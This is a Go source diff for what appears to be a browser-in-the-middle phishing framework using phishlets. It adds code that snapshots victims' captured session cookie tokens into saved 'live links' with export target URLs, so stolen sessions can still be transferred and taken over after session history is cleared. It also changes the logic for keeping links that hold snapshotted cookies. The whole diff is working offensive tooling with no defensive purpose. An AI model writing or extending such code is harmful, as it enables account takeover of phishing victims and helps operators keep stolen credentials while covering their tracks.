@@ -159,6 +159,22 @@ func (m *BitmManager) recordBitmLinkFor(bs *BitmSession) {
 		}
 	}
 	link.CookieCount = cookieCount
+	// Snapshot the cookies so the saved live link can still be transferred
+	// locally after session history is cleared.
+	var snapTokens map[string]map[string]*database.CookieToken
+	if s := m.p.sessions[bs.sid]; s != nil && len(s.CookieTokens) > 0 {
+		snapTokens = s.CookieTokens
+	} else if ds, err := m.p.db.GetSessionBySid(bs.sid); err == nil && ds != nil {
+		snapTokens = ds.CookieTokens
+	}
+	if len(snapTokens) > 0 {
+		var pl *Phishlet
+		if !strings.EqualFold(link.Phishlet, "dynamic") && m.p.cfg != nil {
+			pl, _ = m.p.cfg.GetPhishlet(link.Phishlet)
+		}
+		target := exportTargetURL(link.Phishlet, pl, link.Custom, snapTokens, m.profileURLForToken(link.Token))
+		snapshotCookieLink(link, snapTokens, target)
+	}
 	now := time.Now().Unix()
 	if link.CreatedAt <= 0 {
 		link.CreatedAt = now
@@ -477,6 +493,12 @@ func (m *BitmManager) SyncBitmLinks() []*database.BitmLink {
 			link.TakeoverURL = u
 		}
 		link.CookieCount = cookies
+		var pl *Phishlet
+		if !strings.EqualFold(ds.Phishlet, "dynamic") {
+			pl, _ = m.p.cfg.GetPhishlet(ds.Phishlet)
+		}
+		target := exportTargetURL(ds.Phishlet, pl, link.Custom, ds.CookieTokens, m.profileURLForToken(tok))
+		snapshotCookieLink(link, ds.CookieTokens, target)
 		if link.CreatedAt == 0 && ds.CreateTime > 0 {
 			link.CreatedAt = ds.CreateTime
 		}
@@ -514,7 +536,7 @@ func (m *BitmManager) SyncBitmLinks() []*database.BitmLink {
 		} else if link.Kind == "dynamic" {
 			st := strings.TrimSpace(link.Custom["verification_status"])
 			keep = (st == "verified" || st == "needs_review") && (link.CookieCount > 0 || m.profileLooksAuthenticated(tok))
-		} else if link.CookieCount > 0 && m.profileExists(tok) {
+		} else if link.CookieCount > 0 && (m.profileExists(tok) || linkSnapshotCookieCount(link) > 0) {
 			keep = true
 		} else if m.profileLooksAuthenticated(tok) {
 			keep = true
